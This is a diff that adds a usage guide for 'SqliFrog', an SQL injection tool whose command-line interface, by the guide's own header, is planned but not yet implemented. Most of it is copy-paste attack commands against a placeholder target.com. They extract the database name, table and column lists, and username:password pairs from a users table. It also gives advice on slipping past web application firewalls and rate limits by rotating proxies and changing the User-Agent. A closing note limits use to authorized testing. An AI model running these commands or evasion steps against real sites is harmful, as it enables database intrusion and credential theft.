@@ -1,0 +1,258 @@
+NOTE (v1.1): The CLI flags below (-u, --param, --json, ...) are NOT implemented yet.
+v1.1 is interactive-menu only: run `python main.py` and choose a feature.
+This guide describes the planned CLI. See README.md / CHANGELOG.md.
+
+================================================================================
+                        SqliFrog v1.0 — Command & Usage Guide
+                        Developed by MRFROG (Myanmar)
+                   Distributed free by DOM OF HACK Community
+================================================================================
+
+[ TABLE OF CONTENTS ]
+  1. Quick Lookup: What to Test -> Which Command
+  2. Copy-Paste Ready Commands
+  3. Target Types: GET, POST, Cookie, JSON
+  4. Detection Techniques
+  5. Data Extraction (Blind / Union)
+  6. Bypass: WAF, Bot Protection, Proxy
+  7. Output & Reporting
+  8. Troubleshooting
+  9. Safety Notes
+================================================================================
+
+
+--------------------------------------------------------------------------------
+1. QUICK LOOKUP: WHAT TO TEST -> WHICH COMMAND
+--------------------------------------------------------------------------------
+
++------------------------------------------+---------------------------------------------------+
+| What you want to do                      | Command to use                                    |
++------------------------------------------+---------------------------------------------------+
+| Test a GET parameter                     | python main.py -u "URL"                           |
++------------------------------------------+---------------------------------------------------+
+| Test a POST form (login, etc.)           | python main.py -u "URL" -m POST -d "a=1&b=2"      |
+|                                          | --param field_name                                |
++------------------------------------------+---------------------------------------------------+
+| Set the parameter name manually          | ... --param id                                    |
++------------------------------------------+---------------------------------------------------+
+| Test a page that needs a cookie          | ... --cookie "PHPSESSID=xxx; token=yyy"           |
++------------------------------------------+---------------------------------------------------+
+| Route traffic through a proxy            | ... --proxy "http://127.0.0.1:8080"               |
++------------------------------------------+---------------------------------------------------+
+| Change the User-Agent                    | ... --ua "Mozilla/5.0 ..."                        |
++------------------------------------------+---------------------------------------------------+
+| Run faster / slower                      | ... --threads 20                                  |
++------------------------------------------+---------------------------------------------------+
+| Set request timeout                      | ... --timeout 30                                  |
++------------------------------------------+---------------------------------------------------+
+| Force one technique                      | ... --technique union   (or blind / time / error) |
++------------------------------------------+---------------------------------------------------+
+| Extract data with blind injection        | ... --dump-blind --query-expr "SELECT ..."        |
++------------------------------------------+---------------------------------------------------+
+| Output as JSON                           | ... --json                                        |
++------------------------------------------+---------------------------------------------------+
+| Test a JSON POST body                    | ... -m POST -d '{"user":"admin"}' --param user    |
++------------------------------------------+---------------------------------------------------+
+| Test a specific URL parameter            | ... -u "http://site/x.php?id=1" --param id        |
++------------------------------------------+---------------------------------------------------+
+
+
+--------------------------------------------------------------------------------
+2. COPY-PASTE READY COMMANDS
+--------------------------------------------------------------------------------
+
+[ A ] Test a GET parameter
+      python main.py -u "http://target.com/product.php?id=1"
+
+[ B ] Test a POST login form
+      python main.py -u "http://target.com/login.php" -m POST \
+        -d "username=admin&password=test" --param username
+
+[ C ] Test an authenticated page with a cookie
+      python main.py -u "http://target.com/profile.php?id=1" \
+        --cookie "PHPSESSID=abc123; security=low"
+
+[ D ] Extract the database name (MySQL)
+      python main.py -u "http://target.com/page.php?id=1" \
+        --dump-blind --query-expr "SELECT database()"
+
+[ E ] Extract table names (MySQL)
+      python main.py -u "http://target.com/page.php?id=1" \
+        --dump-blind \
+        --query-expr "SELECT group_concat(table_name) FROM information_schema.tables WHERE table_schema=database()"
+
+[ F ] Extract usernames and passwords (MySQL)
+      python main.py -u "http://target.com/page.php?id=1" \
+        --dump-blind \
+        --query-expr "SELECT group_concat(username,0x3a,password) FROM users"
+
+[ G ] Save a JSON report
+      python main.py -u "http://target.com/page.php?id=1" --json > report.json
+
+
+--------------------------------------------------------------------------------
+3. TARGET TYPES: GET, POST, COOKIE, JSON
+--------------------------------------------------------------------------------
+
+GET:
+  python main.py -u "http://site.com/index.php?id=5&cat=1" --param id
+
+POST form:
+  -d takes key=value pairs separated by &
+  python main.py -u "http://site.com/admin.php" -m POST \
+    -d "username=admin&password=123" --param username
+
+POST JSON:
+  -d takes a JSON string
+  python main.py -u "http://site.com/api/login" -m POST \
+    -d '{"username":"admin","password":"test"}' --param username
+
+Cookie:
+  --cookie "PHPSESSID=3i98j6s0jd...; _tccL_visit=79c..."
+
+Proxy:
+  --proxy "http://127.0.0.1:8080"
+  --proxy "socks5://127.0.0.1:9050"
+
+User-Agent:
+  --ua "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/120.0.0.0 Safari/537.36"
+
+
+--------------------------------------------------------------------------------
+4. DETECTION TECHNIQUES
+--------------------------------------------------------------------------------
+
+--technique all    : Run all techniques (default, recommended)
+--technique union  : UNION-based payloads only
+--technique blind  : Boolean / blind-based only
+--technique time   : Time-based (SLEEP) only
+--technique error  : Error-based only
+
+Note:
+  - Time-based can be slow depending on the target.
+  - UNION may fail, but blind extraction can still recover data.
+
+
+--------------------------------------------------------------------------------
+5. DATA EXTRACTION (BLIND / UNION)
+--------------------------------------------------------------------------------
+
+SqliFrog uses binary search for blind extraction.
+Cost per character: about 7 requests.
+
+Database name:
+  --dump-blind --query-expr "SELECT database()"
+
+Current user:
+  --dump-blind --query-expr "SELECT user()"
+
+List tables:
+  --dump-blind --query-expr "SELECT group_concat(table_name) FROM information_schema.tables WHERE table_schema=database()"
+
+List columns:
+  --dump-blind --query-expr "SELECT group_concat(column_name) FROM information_schema.columns WHERE table_name='users'"
+
+Dump credentials:
+  --dump-blind --query-expr "SELECT group_concat(username,0x3a,password) FROM users"
+
+Note for MSSQL / PostgreSQL:
+  Replace group_concat with string_agg.
+  Example:
+  --query-expr "SELECT string_agg(table_name, ',') FROM information_schema.tables WHERE table_schema='public'"
+
+
+--------------------------------------------------------------------------------
+6. BYPASS: WAF, BOT PROTECTION, PROXY
+--------------------------------------------------------------------------------
+
+6.1 WAF / rate limit
+  - Lower the thread count: --threads 1 or --threads 2
+  - Rotate IPs with --proxy
+  - Change User-Agent with --ua
+  - Tamper strategies are applied automatically
+
+6.2 Bot protection / cookies
+  - Open the page in a browser
+  - DevTools -> Application -> Cookies -> copy the cookie values
+  - Pass them with --cookie "name=value; name2=value2"
+  - A 0-byte baseline often means a missing cookie or User-Agent
+
+6.3 Proxies
+  - Burp Suite:  --proxy "http://127.0.0.1:8080"
+  - SOCKS5:      --proxy "socks5://127.0.0.1:9050"
+
+
+--------------------------------------------------------------------------------
+7. OUTPUT & REPORTING
+--------------------------------------------------------------------------------
+
+Main status lines:
+
+  [*] target     : target URL
+  [*] parameter  : tested parameter and location (query / form)
+  [*] baseline   : normal response size in bytes
+  [+] injection found — technique: boolean / time / error
+  [+] DBMS       : MySQL / PostgreSQL / MSSQL / SQLite / unknown
+  [+] columns    : number of columns
+  [+] visible    : columns shown on screen
+  [+] extracted  : data recovered by blind extraction
+
+Results are printed as a tabulate grid.
+JSON report:
+  python main.py -u "URL" --json > result.json
+
+
+--------------------------------------------------------------------------------
+8. TROUBLESHOOTING
+--------------------------------------------------------------------------------
+
++------------------------------------------+---------------------------------------------------+
+| Problem / Error                          | Check / Fix                                       |
++------------------------------------------+---------------------------------------------------+
+| ModuleNotFoundError: No module named     | Run from the SqliFrog folder:                     |
+| 'core'                                   | cd /storage/emulated/0/SqliFrog                   |
+|                                          | main.py must sit next to core/                    |
++------------------------------------------+---------------------------------------------------+
+| ModuleNotFoundError: No module named     | pip install -r requirements.txt                   |
+| 'aiohttp' or 'tabulate'                  |                                                   |
++------------------------------------------+---------------------------------------------------+
+| [!] target unreachable                   | Check internet, URL, and http vs https            |
+|                                          | If using a proxy, confirm it is running           |
++------------------------------------------+---------------------------------------------------+
+| [!] empty baseline response (0 bytes)    | Test manually with curl:                          |
+|                                          | curl -i -X POST "URL" -d "a=1"                    |
+|                                          | Cookie, User-Agent, or Method may be required     |
++------------------------------------------+---------------------------------------------------+
+| [-] no injection detected                | Verify the parameter name                         |
+|                                          | Try --technique blind / time / error              |
+|                                          | A cookie may be required, or a WAF is blocking    |
++------------------------------------------+---------------------------------------------------+
+| [+] DBMS : unknown                       | Fingerprint payload may be blocked                |
+|                                          | Or the baseline does not match the response       |
++------------------------------------------+---------------------------------------------------+
+| [+] columns : None                       | UNION payload is unusable                         |
+|                                          | Or the baseline is unreliable                     |
++------------------------------------------+---------------------------------------------------+
+| Permission denied (Termux)               | Running from /storage/emulated/0 can fail         |
+|                                          | Copy first and run:                               |
+|                                          | cp -r /storage/emulated/0/SqliFrog ~/SqliFrog     |
++------------------------------------------+---------------------------------------------------+
+| KeyboardInterrupt                        | Ctrl+C was pressed; this is normal                |
++------------------------------------------+---------------------------------------------------+
+
+
+--------------------------------------------------------------------------------
+9. SAFETY NOTES
+--------------------------------------------------------------------------------
+
+- Use this tool for education and authorized testing only.
+- Testing any system without permission can be illegal.
+- High request volume can affect the target; use --threads responsibly.
+- Always verify what you are testing before you run it.
+
+================================================================================
+Developer  : MRFROG (Myanmar)
+Community  : DOM OF HACK
+Version    : 1.0
+Free Distribution
+================================================================================
